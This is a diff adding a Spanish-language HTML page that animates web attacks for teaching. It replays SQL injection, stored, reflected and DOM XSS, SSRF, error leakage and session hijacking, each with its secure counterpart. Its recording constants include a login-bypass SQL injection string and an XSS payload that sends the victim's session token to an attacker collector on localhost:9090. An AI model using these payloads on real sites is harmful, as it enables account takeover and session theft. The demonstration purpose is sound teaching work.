@@ -1,0 +1,523 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>Visualizador de ataques</title>
+  <style>
+    :root { --lat: 240px; }          /* Ancho de la barra lateral; vale 0 cuando está cerrada. */
+    body.cerrado { --lat: 0px; }
+    html, body { margin: 0; height: 100%; overflow: hidden; color: #1f2a37; font-family: "Segoe UI", system-ui, Arial, sans-serif; }
+    svg { position: fixed; top: 0; right: 0; bottom: 0; left: var(--lat); height: 100vh; cursor: pointer; transition: left .25s; }
+    /* Botón para mostrar u ocultar la barra lateral */
+    #btnLat { position: fixed; top: 14px; left: calc(var(--lat) + 8px); z-index: 20; width: 40px; height: 40px;
+      font-size: 18px; line-height: 1; padding: 0; transition: left .25s; }
+    #mundo, #paquete { transition: transform 1.2s ease-in-out, opacity .3s; }
+    .caja { position: fixed; background: #fff; border: 1px solid #dde3ea; border-radius: 12px; box-shadow: 0 4px 18px #14284619; }
+    .hud { position: fixed; top: 20px; left: calc(var(--lat) + 60px); right: 12px; display: flex; align-items: center;
+      gap: 12px; color: #68727f; font-weight: 700; transition: left .25s; flex-wrap: wrap; }
+    #flujo { font-size: 22px; font-weight: 800; color: #1f2a37; }
+    .badge { font-size: 14px; padding: 3px 12px; border-radius: 999px; }
+    .badge:empty { display: none; }
+    .vulnerable { background: #fbeceb; color: #c0392b; } .seguro { background: #e8f4ed; color: #1e824c; }
+    #narracion { left: calc(50% + var(--lat) / 2); bottom: 90px; transform: translateX(-50%);
+      width: min(900px, calc(100vw - var(--lat) - 60px)); box-sizing: border-box; transition: left .25s;
+      padding: 16px 26px; font-size: 23px; line-height: 1.35; text-align: center; }
+    #panel { top: 70px; right: 26px; width: min(480px, calc(100vw - 40px)); max-height: calc(100vh - 230px); box-sizing: border-box; overflow: auto; padding: 14px 18px; display: none; }
+    .entrada { margin-bottom: 12px; padding-bottom: 10px; border-bottom: 1px solid #eef1f5; }
+    #btnPanel.nuevo { background: #1f2a37; color: #fff; }
+    #punto { width: 11px; height: 11px; border-radius: 50%; background: #c0392b; } #punto.on { background: #1e824c; }
+    /* Barra lateral con el selector de flujos */
+    #lateral { position: fixed; top: 0; left: 0; bottom: 0; width: 240px; background: #fff;
+      border-right: 1px solid #dde3ea; padding: 64px 14px 18px; overflow: auto; box-sizing: border-box;
+      z-index: 15; transform: translateX(0); transition: transform .25s; }
+    body.cerrado #lateral { transform: translateX(-100%); }
+    .lat-tit { font-size: 13px; font-weight: 700; text-transform: uppercase; letter-spacing: .5px; color: #68727f; margin: 2px 4px 12px; }
+    .grab { background: #fff; border: 1px solid #dde3ea; border-radius: 10px; padding: 11px 12px;
+      margin-bottom: 10px; cursor: pointer; transition: border-color .15s, background .15s; }
+    .grab:hover { border-color: #aab8c6; background: #f8fafc; }
+    .grab.activa { border-color: #1f2a37; box-shadow: inset 3px 0 0 #1f2a37; }
+    .grab .g-cod { font-size: 11px; font-weight: 700; color: #fff; background: #1f2a37; padding: 1px 8px; border-radius: 10px; }
+    .grab .g-nom { font-size: 15px; font-weight: 700; color: #1f2a37; margin: 7px 0 0; }
+    .visible { display: block !important; }
+    .etq { font-size: 13px; font-weight: 600; color: #68727f; margin-bottom: 8px; }
+    pre { margin: 0; font: 13px/1.8 Consolas, monospace; white-space: pre-wrap; word-break: break-all; max-height: 36vh; overflow: auto; }
+    .tok { padding: 2px 5px; border-radius: 4px; cursor: pointer; border-bottom: 2px solid; }
+    .tok.activo { box-shadow: 0 0 0 2px currentColor; font-weight: 700; }
+    .rojo { background: #fde8e6; color: #b8251a; } .naranja { background: #fef0e1; color: #b45309; }
+    .amarillo { background: #fef9c3; color: #854d0e; } .morado { background: #f3e8ff; color: #6b21a8; }
+    .azul { background: #e6f2ff; color: #1d4ed8; } .verde { background: #e6f7ed; color: #166534; }
+    .gris { background: #f1f4f8; color: #475569; }
+    #exp { margin-top: 12px; padding: 11px 13px; border-radius: 8px; background: #f8fafc; border-left: 4px solid #cbd5e1; font-size: 14.5px; }
+    #exp b { display: block; font-size: 12px; text-transform: uppercase; margin-bottom: 4px; }
+    @keyframes fluir { to { stroke-dashoffset: -28; } } .flujo { animation: fluir 1s linear infinite; }
+    .controles { right: 26px; bottom: 34px; display: flex; gap: 8px; padding: 8px 10px; flex-wrap: wrap; max-width: calc(100vw - 52px); justify-content: flex-end; }
+    button { background: #fff; border: 1px solid #cdd3db; border-radius: 6px; padding: 7px 12px; font: inherit; font-size: 13px; cursor: pointer; }
+    button:hover { background: #f2f3f5; }
+    .ayuda { position: fixed; left: calc(var(--lat) + 24px); bottom: 36px; font-size: 12.5px; color: #9aa6b2; transition: left .25s; }
+
+    /* ---- Pantallas pequeñas: la barra se superpone y no desplaza el diagrama ---- */
+    @media (max-width: 820px) {
+      :root, body.cerrado { --lat: 0px; }            /* El diagrama ocupa todo el ancho. */
+      #lateral { box-shadow: 0 0 40px rgba(20,40,70,.25); }
+      #btnLat { left: 8px; }
+      .hud { left: 60px; top: 12px; font-size: 13px; }
+      #flujo { font-size: 17px; }
+      #narracion { font-size: 16px; bottom: 120px; padding: 11px 15px; width: calc(100vw - 24px); }
+      #panel { top: 62px; left: 12px; right: 12px; width: auto; max-height: 55vh; }
+      .ayuda { display: none; }                        /* Los atajos de teclado no aplican en pantallas táctiles. */
+      .controles { right: 12px; left: 12px; bottom: 12px; justify-content: center; max-width: none; }
+    }
+  </style>
+</head>
+<body>
+<svg id="lienzo" viewBox="0 0 1280 720"><g id="mundo"></g></svg>
+<div class="hud">Flujo <span id="flujo">En espera</span><span class="badge gris" id="cod"></span>
+  <span class="badge" id="modo"></span><span id="punto" title="conexión en vivo con el sitio"></span></div>
+<div class="caja" id="narracion">Esperando acciones del sitio… o elige un flujo en el panel de la izquierda.</div>
+<div class="caja" id="panel"><div id="entradas"></div><div id="exp"></div></div>
+<div class="ayuda">Clic, espacio o flecha → avanzar · A automático · H peticiones y consultas</div>
+<div class="caja controles">
+  <button id="btnAuto">Automático: no</button>
+  <button id="btnSig">Siguiente ▶</button>
+  <button id="btnPanel">Peticiones y consultas</button>
+</div>
+
+<button id="btnLat" title="Mostrar u ocultar los flujos">☰</button>
+<div id="lateral">
+  <div class="lat-tit">Flujos</div>
+  <div id="menu-lista"></div>
+</div>
+
+<script src="js/visor-reglas.js"></script>
+<script>
+  const $ = (id) => document.getElementById(id);
+  const C = { azul: '#2d7fd0', rojo: '#c0392b', verde: '#1e824c', gris: '#c7cdd6', tenue: '#68727f' };
+  const NODOS = {
+    atacante:  { x: 180,  y: 120, t: 'Atacante',         s: 'puerto 9090' },
+    navegador: { x: 180,  y: 380, t: 'Navegador',        s: 'usuario / víctima' },
+    servidor:  { x: 640,  y: 380, t: 'Servidor sitio',   s: 'puerto 8080' },
+    bd:        { x: 1080, y: 210, t: 'Base de datos',    s: 'MySQL' },
+    interno:   { x: 1080, y: 550, t: 'Servicio interno', s: 'puerto 9000' },
+  };
+
+  // ---- Dibujo del escenario ----
+  function svg(tag, attrs, padre = $('mundo')) {
+    const e = document.createElementNS('http://www.w3.org/2000/svg', tag);
+    for (const k in attrs) e.setAttribute(k, attrs[k]);
+    return padre.appendChild(e);
+  }
+  function linea(a, b, color, flujo) {
+    const l = svg('line', { x1: NODOS[a].x, y1: NODOS[a].y, x2: NODOS[b].x, y2: NODOS[b].y, stroke: color, 'stroke-width': 2.5, 'stroke-dasharray': '7 7' });
+    if (flujo) l.classList.add('flujo');
+    return l;
+  }
+  linea('navegador', 'servidor', C.gris, 1); linea('servidor', 'bd', C.gris, 1); linea('servidor', 'interno', C.gris, 1);
+  const exfil = linea('navegador', 'atacante', '#e4b7b2');
+  for (const id in NODOS) {
+    const n = NODOS[id];
+    n.caja = svg('rect', { x: n.x - 92, y: n.y - 44, width: 184, height: 88, rx: 11, fill: '#fff', stroke: '#d4dae2', 'stroke-width': 2 });
+    svg('text', { x: n.x, y: n.y - 2, 'text-anchor': 'middle', 'font-size': 22, 'font-weight': 600 }).textContent = n.t;
+    svg('text', { x: n.x, y: n.y + 24, 'text-anchor': 'middle', fill: C.tenue, 'font-size': 15 }).textContent = n.s;
+    n.estado = svg('text', { x: n.x, y: n.y + 70, 'text-anchor': 'middle', 'font-size': 18, 'font-weight': 600 });
+  }
+  const paquete = svg('g', { id: 'paquete', opacity: 0 });
+  const pqCaja = svg('rect', { x: -70, y: -17, width: 140, height: 34, rx: 8, fill: '#fff', 'stroke-width': 2.5 }, paquete);
+  const pqTexto = svg('text', { y: 5, 'text-anchor': 'middle', 'font-size': 15, 'font-weight': 700 }, paquete);
+
+  // ---- Movimiento con transiciones CSS ----
+  const esperar = (ms) => new Promise((r) => setTimeout(r, ms));
+  function camara(x, y, s) { $('mundo').style.transform = `translate(${640 - x * s}px, ${360 - y * s}px) scale(${s})`; }
+  const vistaGeneral = () => camara(560, 360, 0.62);
+  function ponerPaquete(id, animar) {
+    paquete.style.transition = animar ? '' : 'none';
+    paquete.style.transform = `translate(${NODOS[id].x}px, ${NODOS[id].y}px)`;
+    paquete.getBoundingClientRect(); paquete.style.transition = '';
+  }
+  vistaGeneral(); ponerPaquete('navegador');
+
+  // ---- Panel "Peticiones y consultas" ----
+  // Guarda la petición HTTP del flujo actual y lo que agrega cada paso en su campo d.
+  // No se abre automáticamente; el botón se resalta cuando hay contenido nuevo.
+  let http = null, httpNuevo = false, entradas = [];
+  function agregar(d) {
+    entradas.push(d); pintarPanel();
+    if (!$('panel').classList.contains('visible')) $('btnPanel').classList.add('nuevo');
+  }
+  function pintarPanel() {
+    const cont = $('entradas'), exp = $('exp');
+    const todas = (http ? [['Petición HTTP', http.detalle, C.azul, 'http', http.modo]] : []).concat(entradas);
+    cont.innerHTML = '';
+    exp.style.borderLeftColor = '#cbd5e1';
+    exp.textContent = todas.length ? 'Haz clic en un bloque de color para ver qué hace esa parte.' : 'Todavía no hay peticiones ni consultas en este flujo.';
+    for (const [titulo, texto, color, tipo, modo] of todas) {
+      const div = document.createElement('div'), etq = document.createElement('div'), pre = document.createElement('pre');
+      div.className = 'entrada'; etq.className = 'etq'; etq.textContent = titulo; etq.style.color = color;
+      for (const s of (tipo && disecar(tipo, texto, modo)) || [{ t: texto }]) {
+        if (!s.col) { pre.append(s.t); continue; }
+        const sp = document.createElement('span');
+        sp.className = 'tok ' + s.col; sp.textContent = s.t; sp.title = s.etq;
+        sp.onclick = (e) => {
+          e.stopPropagation();
+          cont.querySelectorAll('.activo').forEach((x) => x.classList.remove('activo'));
+          sp.classList.add('activo');
+          exp.style.borderLeftColor = getComputedStyle(sp).color;
+          exp.innerHTML = ''; const b = document.createElement('b'); b.textContent = s.etq; b.style.color = exp.style.borderLeftColor;
+          exp.append(b, s.exp);
+          ponerAuto(false);   // Detiene el modo automático para dar tiempo a la explicación.
+        };
+        pre.append(sp);
+      }
+      div.append(etq, pre); cont.append(div);
+    }
+  }
+  function limpiar() {
+    for (const id in NODOS) { NODOS[id].caja.setAttribute('stroke', '#d4dae2'); NODOS[id].estado.textContent = ''; }
+    exfil.classList.remove('flujo'); exfil.setAttribute('stroke', '#e4b7b2');
+  }
+
+  // ---- Ejecución de un paso ----
+  // Cada paso es un objeto y sus campos se aplican en este orden:
+  // - inicio: modo. Limpia el escenario.
+  // - desde: nodo. Coloca el paquete sin animación.
+  // - n: texto de la narración.
+  // - d: [título, texto, color, tipo, modo]. Agrega una entrada al panel de peticiones.
+  // - x: true. Activa la línea de robo hacia el atacante.
+  // - p: [texto, color]. Muestra el paquete.
+  // - a: nodo o lista de nodos. Mueve el paquete y la cámara.
+  // - r: [nodo, color, estado]. Marca el estado de un nodo.
+  // - fin: true. Reinicia el escenario y deja el visualizador en espera.
+  async function ejecutar(p) {
+    if (p.inicio !== undefined) {
+      limpiar(); entradas = []; pintarPanel(); $('btnPanel').classList.remove('nuevo');
+      $('modo').className = 'badge ' + p.inicio;
+      $('modo').textContent = { vulnerable: 'Vulnerable', seguro: 'Seguro' }[p.inicio] || '';
+      vistaGeneral();
+    }
+    if (p.desde) ponerPaquete(p.desde);
+    if (p.n) $('narracion').textContent = p.n;
+    if (p.d) agregar(p.d);
+    if (p.x) { exfil.setAttribute('stroke', C.rojo); exfil.classList.add('flujo'); }
+    if (p.p) { pqTexto.textContent = p.p[0]; pqTexto.setAttribute('fill', p.p[1]); pqCaja.setAttribute('stroke', p.p[1]); paquete.style.opacity = 1; }
+    for (const id of [].concat(p.a || [])) { camara(NODOS[id].x, NODOS[id].y, 1.05); ponerPaquete(id, true); await esperar(1250); }
+    if (p.r) { const n = NODOS[p.r[0]]; n.caja.setAttribute('stroke', p.r[1]); n.estado.textContent = p.r[2]; n.estado.setAttribute('fill', p.r[1]); }
+    if (p.fin) {
+      paquete.style.opacity = 0; vistaGeneral(); limpiar();
+      $('panel').classList.remove('visible'); $('btnPanel').classList.remove('nuevo');
+      $('modo').textContent = ''; $('flujo').textContent = 'En espera'; $('cod').textContent = '';
+      // Si hay otro flujo en cola, por ejemplo la víctima abriendo el muro, se indica que falta.
+      const hayMas = cola.some((e) => ESCENAS[e.paso] && ESCENAS[e.paso](e).length);
+      $('narracion').textContent = hayMas ? 'Aún hay más: clic para continuar ▶' : 'Listo. Esperando la siguiente acción…';
+    }
+  }
+
+  // ---- Escenas: cada evento del sitio se convierte en una lista de pasos ----
+  const color = (m) => m === 'seguro' ? C.verde : C.rojo;
+  const tienePayload = (t) => /onerror|<script|<img|javascript:/i.test(t || '');
+  // En vivo se usa el token real de la sesión, ya que el visualizador corre en el mismo
+  // navegador. Si no existe, como al reproducir una grabación, se usa uno de ejemplo.
+  const token = () => {
+    try { const t = localStorage.getItem('token'); if (t) return t; } catch (e) {}
+    return 'eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.' +
+      'eyJzdWIiOiJhZG1pbiIsIm5vbWJyZSI6IkFuYSBBZG1pbiIsInJvbCI6ImFkbWluIn0.' +
+      'K3f8s0Zq1pLxV7nR2mB9cD';
+  };
+
+  const ESCENAS = {
+    LOGIN: ({ modo, detalle }) => [
+      { inicio: modo, desde: 'navegador', p: ['Login', C.azul],
+        n: modo === 'vulnerable' ? 'El atacante envía el formulario de acceso.' : 'El usuario envía el formulario de acceso.' },
+      { n: 'La petición viaja al servidor.', a: 'servidor', r: ['servidor', C.azul, 'Recibe el login'] },
+      { r: ['servidor', color(modo), 'Arma la consulta'], d: ['Consulta SQL', detalle, color(modo), 'sql', modo],
+        n: modo === 'vulnerable' ? 'El servidor pega el texto escrito dentro de la consulta SQL.' : 'El servidor arma la consulta con parámetros: el texto va aparte, nunca como código.' },
+      { n: 'La consulta viaja a la base de datos.', p: ['Consulta SQL', color(modo)], a: 'bd', r: ['bd', color(modo), 'Ejecuta la consulta'] },
+    ],
+    LOGIN_FIN: ({ modo, detalle }) => {
+      const entra = detalle !== 'denegado', c = entra ? color(modo) : C.verde;
+      return [
+        { p: ['Resultado', c], a: 'servidor', r: ['servidor', c, entra ? 'Entra: ' + detalle : 'Acceso denegado'],
+          n: entra ? 'La base de datos devolvió a ' + detalle + (modo === 'vulnerable' ? ': entró sin la contraseña correcta.' : '.')
+                   : 'La base de datos no encontró coincidencias. Acceso denegado.' },
+        // Respuesta al navegador. Si el acceso se concede, incluye el token de sesión.
+        // En modo vulnerable el token queda en localStorage; en modo seguro va en una cookie HttpOnly.
+        entra && modo === 'seguro'
+          ? { p: ['Cookie HttpOnly', c], a: 'navegador', r: ['navegador', c, 'Cookie protegida'],
+              n: 'El servidor entrega la sesión de ' + detalle + ' en una cookie HttpOnly. JavaScript no puede leerla, así que un XSS no puede robarla.' }
+          : entra
+          ? { p: ['Token de sesión', c], a: 'navegador', r: ['navegador', c, 'Guarda el token'],
+              n: 'El servidor responde con un token de sesión: con él, el navegador ya queda dentro como ' + detalle + '.',
+              d: ['Token de sesión recibido', token(), c, 'jwt'] }
+          : { p: ['Acceso denegado', c], a: 'navegador', r: ['navegador', c, 'Sin acceso'],
+              n: 'El servidor responde que el acceso fue denegado; no entrega ningún token.' },
+        { fin: true },
+      ];
+    },
+    MURO_GUARDA: ({ detalle }) => {
+      const c = tienePayload(detalle) ? C.rojo : C.azul;
+      return [
+        { inicio: '', desde: 'navegador', r: ['navegador', c, 'Publica'], p: ['Comentario', c],
+          n: c === C.rojo ? 'El atacante publica un comentario con código oculto.' : 'Se publica un comentario en el muro.',
+          d: ['Comentario que viaja', detalle, c, 'xss', 'vulnerable'] },
+        { n: 'El comentario llega al servidor.', a: 'servidor' },
+        { n: 'Se guarda en la base de datos.', a: 'bd', r: ['bd', c, 'Guardado'] },
+        { n: c === C.rojo ? 'El servidor confirma que se publicó. El código quedó guardado esperando a que alguien abra el muro.'
+                          : 'El servidor confirma que el comentario se publicó.',
+          p: ['Publicado', c], a: ['servidor', 'navegador'], r: ['navegador', c, 'Publicado'] },
+        { fin: true },
+      ];
+    },
+    // El servidor envía este evento cada vez que se carga el muro. Si el último comentario
+    // no contiene código, no hay nada que mostrar.
+    MURO_RENDER: ({ modo, detalle }) => {
+      if (!tienePayload(detalle)) return [];
+      const ataca = modo === 'vulnerable';
+      return [
+        { inicio: modo, desde: 'servidor', p: ['Comentario', color(modo)], d: ['Comentario servido a la víctima', detalle, color(modo), 'xss', modo],
+          n: modo === 'vulnerable' ? 'La víctima abre el muro; el navegador interpreta el comentario como HTML.' : 'La víctima abre el muro; el comentario llegó escapado, es solo texto.' },
+        { a: 'navegador' },
+        ...(ataca ? [
+          { r: ['navegador', C.rojo, 'Script ejecutado'], n: 'El script se ejecuta y roba la sesión de la víctima.', x: true,
+            p: ['Sesión robada', C.rojo], d: ['Dato robado', 'token de sesión robado\n' + token(), C.rojo, 'jwt'] },
+          { n: 'La sesión robada llega al servidor del atacante.', a: 'atacante', r: ['atacante', C.rojo, 'Sesión recibida'] },
+        ] : [
+          { r: ['navegador', C.verde, 'Se muestra como texto'], n: 'No se ejecuta nada. El ataque quedó neutralizado.' },
+        ]),
+        { fin: true },
+      ];
+    },
+    // XSS reflejado: el término va en la URL, el servidor lo devuelve y el navegador lo ejecuta.
+    REFLEJADO: ({ modo, detalle }) => {
+      const hayPayload = tienePayload(detalle);           // el término trae código
+      const ataca = modo === 'vulnerable' && hayPayload;  // solo en vulnerable el código se ejecuta
+      return [
+        { inicio: modo, desde: 'navegador', p: ['Búsqueda', C.azul], d: ['Término en la URL', detalle, color(modo), 'xss', modo],
+          n: hayPayload ? 'La víctima abre un enlace con un término de búsqueda manipulado.' : 'La víctima busca un término normal.' },
+        { a: 'servidor', r: ['servidor', color(modo), modo === 'vulnerable' ? 'Refleja sin escapar' : 'Escapa la entrada'],
+          n: modo === 'vulnerable' ? 'El servidor devuelve el término tal cual dentro de la respuesta.' : 'El servidor devuelve el término escapado.' },
+        { p: ['Respuesta', color(modo)], a: 'navegador', r: ['navegador', color(modo), ataca ? 'Script ejecutado' : 'Texto'],
+          n: ataca ? 'El navegador interpreta la respuesta como HTML y el script se ejecuta.'
+            : hayPayload ? 'El término llegó escapado: el navegador lo muestra como texto y no se ejecuta.'
+            : 'El término es texto normal: el navegador lo muestra y no hay código que ejecutar.' },
+        ...(ataca ? [
+          { x: true, p: ['Sesión robada', C.rojo], d: ['Dato robado', 'token de sesión robado\n' + token(), C.rojo, 'jwt'],
+            a: 'atacante', r: ['atacante', C.rojo, 'Sesión recibida'], n: 'La sesión robada llega al servidor del atacante.' },
+        ] : []),
+        { fin: true },
+      ];
+    },
+    // XSS basado en DOM: todo ocurre en el navegador y el servidor no participa.
+    DOM: ({ modo, detalle }) => {
+      const ataca = modo === 'vulnerable' && tienePayload(detalle);
+      return [
+        // El primer paso se anima solo: el enlace manipulado viaja del atacante a la víctima.
+        { inicio: modo, desde: 'atacante', p: ['URL con carga', C.azul], a: 'navegador',
+          d: ['Carga leída de la propia URL', detalle, color(modo), 'xss_dom', modo],
+          n: 'El atacante le manda a la víctima un enlace manipulado. La carga va dentro de la URL.' },
+        { r: ['navegador', color(modo), modo === 'vulnerable' ? 'Lee la URL e inyecta' : 'Lee la URL como texto'],
+          n: ataca
+            ? 'Un script del propio navegador toma la carga de la URL y la mete al DOM con innerHTML. El servidor nunca se entera.'
+            : 'El navegador muestra la carga como texto (textContent). Nada se ejecuta.' },
+        ...(ataca ? [
+          { x: true, p: ['Sesión robada', C.rojo], d: ['Dato robado', 'token de sesión robado\n' + token(), C.rojo, 'jwt'],
+            a: 'atacante', r: ['atacante', C.rojo, 'Sesión recibida'], n: 'El script roba la sesión y la envía al atacante. El servidor nunca intervino.' },
+        ] : []),
+        { fin: true },
+      ];
+    },
+    FOTO: ({ modo, detalle }) => [
+      { inicio: modo, desde: 'navegador', n: 'El servidor va a buscar la dirección de la foto.', p: ['Buscar foto', C.azul],
+        d: ['Dirección solicitada', detalle, C.azul, 'ssrf_url'] },
+      { a: 'servidor', r: ['servidor', color(modo), 'Procesa la URL'],
+        n: /localhost:9000|\/interno|127\.0\.0\.1:9000/i.test(detalle || '')
+          ? (modo === 'vulnerable' ? 'La dirección es interna, pero el servidor no valida.' : 'La dirección apunta al servicio interno.')
+          : 'El servidor procesa la dirección.' },
+    ],
+    FOTO_RESPUESTA: ({ detalle }) => (detalle || '').includes('CONFIGURACION INTERNA') ? [
+      { n: 'El servidor va por el recurso interno.', a: 'interno', r: ['interno', C.rojo, 'Entrega secretos'] },
+      { n: 'El servicio interno devuelve su configuración secreta.', d: ['Fuga del servicio interno', detalle, C.rojo, 'ssrf_fuga'] },
+      { n: 'Esos secretos terminan en manos del atacante.', a: ['servidor', 'navegador'], r: ['navegador', C.rojo, 'Recibe secretos'] },
+      { fin: true },
+    ] : [
+      { n: 'El servidor recibió una imagen normal.', fin: true },
+    ],
+    FOTO_BLOQUEO: ({ detalle }) => [
+      { r: ['servidor', C.verde, 'Bloqueado'], n: 'El servidor valida el destino y lo bloquea antes de salir.',
+        d: ['Motivo del bloqueo', detalle, C.verde, 'ssrf_bloqueo'] },
+      { fin: true },
+    ],
+    // La consulta ya llegó a la base de datos (en vivo, la escena LOGIN la trajo hasta aquí).
+    // Por eso esta escena continúa desde la base de datos y no reinicia el viaje desde el navegador.
+    ERROR: ({ modo, detalle }) => [
+      { inicio: modo, desde: 'bd', p: ['Consulta', color(modo)], r: ['bd', C.rojo, 'Falla la consulta'],
+        n: 'La consulta se ejecuta con un valor inválido y falla en la base de datos.' },
+      modo === 'vulnerable'
+        ? { p: ['Detalle del error', C.rojo], a: 'servidor', r: ['servidor', C.rojo, 'Filtra el error'],
+            n: 'El servidor recibe el error y responde con el detalle interno completo.',
+            d: ['Respuesta al usuario (fuga)', detalle, C.rojo, 'error', 'vulnerable'] }
+        : { p: ['Detalle del error', C.verde], a: 'servidor', r: ['servidor', C.verde, 'Oculta el detalle'],
+            n: 'El servidor recibe el error y responde un mensaje genérico; el detalle queda en el log.',
+            d: ['Respuesta al usuario', 'Ocurrió un error. Intenta más tarde. (código ERR-500)', C.verde, 'error', 'seguro'] },
+      modo === 'vulnerable'
+        ? { p: ['Detalle interno', C.rojo], a: 'navegador', r: ['navegador', C.rojo, 'Recibe el detalle'],
+            n: 'El detalle interno llega al navegador del usuario. Esa es la fuga de información.' }
+        : { p: ['Mensaje genérico', C.verde], a: 'navegador', r: ['navegador', C.verde, 'Recibe el mensaje'],
+            n: 'Al navegador solo llega el mensaje genérico; el detalle técnico se quedó en el servidor.' },
+      { fin: true },
+    ],
+    // Secuestro de sesión: el atacante reutiliza el token robado y entra como la víctima.
+    SECUESTRO: ({ detalle }) => {
+      const v = detalle || 'la víctima';
+      return [
+        { inicio: 'vulnerable', desde: 'atacante', n: 'El atacante reutiliza el token de sesión robado.', r: ['atacante', C.rojo, 'Tiene el token'],
+          d: ['Token robado', 'sesión de ' + v + '\n' + token(), C.rojo, 'jwt'], p: ['Token de la víctima', C.rojo] },
+        { n: 'Lo manda al servidor como si fuera la víctima.', a: 'servidor' },
+        { r: ['servidor', C.rojo, 'Acepta el token'], n: 'El servidor acepta el token y responde como si fuera la víctima.',
+          d: ['Sesión aceptada', 'Entra como ' + v + ', sin contraseña.', C.rojo] },
+        { a: 'atacante', r: ['atacante', C.rojo, 'Dentro como ' + v], n: 'El atacante queda dentro de la cuenta, desde otro lado y sin la contraseña.' },
+        { fin: true },
+      ];
+    },
+  };
+  const NOMBRES = {
+    LOGIN: ['Inyección SQL', 'A05'], MURO: ['Cross site scripting almacenado', 'A05'],
+    REFLEJADO: ['Cross site scripting reflejado', 'A05'],
+    DOM: ['Cross site scripting basado en DOM', 'A05'],
+    FOTO: ['Falsificación de peticiones del lado del servidor (SSRF)', 'A01'],
+    ERROR: ['Manejo de errores', 'A10'], SECUESTRO: ['Secuestro de sesión', 'A05'],
+  };
+
+  // ---- Reproducción, paso a paso por defecto ----
+  let auto = false, siguiente = null, timer = null;
+  function ponerAuto(v) {
+    auto = v; $('btnAuto').textContent = 'Automático: ' + (v ? 'sí' : 'no');
+    clearTimeout(timer); if (v) avanzar();
+  }
+  function avanzar() { clearTimeout(timer); if (siguiente) { const r = siguiente; siguiente = null; r(); } }
+  const esperarClic = () => new Promise((r) => { siguiente = r; if (auto) timer = setTimeout(avanzar, 1500); });
+
+  const cola = []; let ocupado = false, gen = 0;
+  async function reproducir() {
+    if (ocupado) return;
+    ocupado = true;
+    const miGen = gen;    // Si inicia otra grabación, esta reproducción se detiene.
+    let primero = true;   // Solo el primer paso arranca solo; los demás esperan un clic.
+    while (cola.length) {
+      if (miGen !== gen) return;
+      const ev = cola.shift();
+      if (ev.paso === 'HTTP') { http = ev; httpNuevo = true; continue; }
+      if (!ESCENAS[ev.paso]) continue;
+      const pasos = ESCENAS[ev.paso](ev);
+      if (!pasos.length) { httpNuevo = false; continue; }
+      // Un flujo nuevo sin petición propia, como el secuestro, no hereda la del flujo anterior.
+      if (pasos[0].inicio !== undefined) { if (!httpNuevo) http = null; httpNuevo = false; }
+      for (let i = 0; i < pasos.length; i++) {
+        if (!primero) await esperarClic();
+        if (miGen !== gen) return;
+        primero = false;
+        if (i === 0) [$('flujo').textContent, $('cod').textContent] = NOMBRES[ev.paso.split('_')[0]];
+        $('btnSig').textContent = `Siguiente ▶ ${i + 1}/${pasos.length}`;
+        try { await ejecutar(pasos[i]); } catch (e) { console.error(e); }
+      }
+    }
+    $('btnSig').textContent = 'Siguiente ▶';
+    ocupado = false;
+  }
+  // Punto de entrada de los eventos en vivo del sitio, igual que los de una grabación.
+  function recibir(ev) { cola.push(ev); reproducir(); }
+
+  // ---- Grabaciones ----
+  // Cada grabación es una lista fija de eventos, del mismo tipo que consumen las escenas.
+  // No dependen del sitio ni de ninguna conexión, y sirven como respaldo de la demostración en vivo.
+  const INYECCION = "SELECT * FROM usuarios WHERE usuario = 'admin' AND contrasena = '' OR '1'='1'";
+  const PAYLOAD = "<img src=x onerror=\"new Image().src='http://localhost:9090/recolectar?token='+encodeURIComponent(localStorage.getItem('token'))\">";
+  const PAYLOAD_ESC = "&lt;img src=x onerror=&quot;new Image().src=&#39;http://localhost:9090/recolectar?token=&#39;+encodeURIComponent(localStorage.getItem(&#39;token&#39;))&quot;&gt;";
+  const FUGA = '{"aviso":"CONFIGURACION INTERNA - no deberia ser accesible desde fuera","db_usuario":"root","db_password":"R00t-Pr0d-2026!","api_key_pagos":"sk_live_9f8a7b6c5d4e3f2a1b0c","aws_secret":"wJalrXUtnFEMI/K7MDENG/bPxRfiCYEXAMPLEKEY"}';
+  const STACK = "org.springframework.jdbc.BadSqlGrammarException: StatementCallback; bad SQL grammar [SELECT * FROM usuarios WHERE usuario = 'admin' AND contrasena = ''']\nCausa: java.sql.SQLSyntaxErrorException: You have an error in your SQL syntax; check the manual that corresponds to your MySQL server version for the right syntax to use near ''''' at line 1";
+
+  const GRABACIONES = [
+    { id: 'sql', cod: 'A05', nom: 'Inyección SQL', desc: 'El atacante entra como administrador sin la contraseña. Luego, la versión segura.',
+      eventos: [
+        { paso: 'LOGIN', modo: 'vulnerable', detalle: INYECCION },
+        { paso: 'LOGIN_FIN', modo: 'vulnerable', detalle: 'admin' },
+        { paso: 'LOGIN', modo: 'seguro', detalle: 'SELECT * FROM usuarios WHERE usuario = ? AND contrasena = ?' },
+        { paso: 'LOGIN_FIN', modo: 'seguro', detalle: 'denegado' },
+      ] },
+    { id: 'xss', cod: 'A05', nom: 'XSS y robo de sesión', desc: 'Un comentario con código roba el token de la víctima; el atacante lo reutiliza. Luego, la versión segura.',
+      eventos: [
+        { paso: 'MURO_GUARDA', modo: '-', detalle: PAYLOAD },
+        { paso: 'MURO_RENDER', modo: 'vulnerable', detalle: PAYLOAD },
+        { paso: 'SECUESTRO', modo: 'vulnerable', detalle: 'admin' },
+        { paso: 'MURO_GUARDA', modo: '-', detalle: PAYLOAD },
+        { paso: 'MURO_RENDER', modo: 'seguro', detalle: PAYLOAD_ESC },
+      ] },
+    { id: 'reflejado', cod: 'A05', nom: 'XSS reflejado (URL)', desc: 'El ataque va en la URL; el servidor lo refleja y se ejecuta. Luego, la versión segura.',
+      eventos: [
+        { paso: 'REFLEJADO', modo: 'vulnerable', detalle: PAYLOAD },
+        { paso: 'REFLEJADO', modo: 'seguro', detalle: PAYLOAD_ESC },
+      ] },
+    { id: 'dom', cod: 'A05', nom: 'XSS basado en DOM', desc: 'La carga va en la URL y un script del navegador la inyecta, sin pasar por el servidor. Luego, la versión segura.',
+      eventos: [
+        { paso: 'DOM', modo: 'vulnerable', detalle: '/demostraciones.html?saludo=' + PAYLOAD },
+        { paso: 'DOM', modo: 'seguro', detalle: '/demostraciones.html?saludo=' + PAYLOAD },
+      ] },
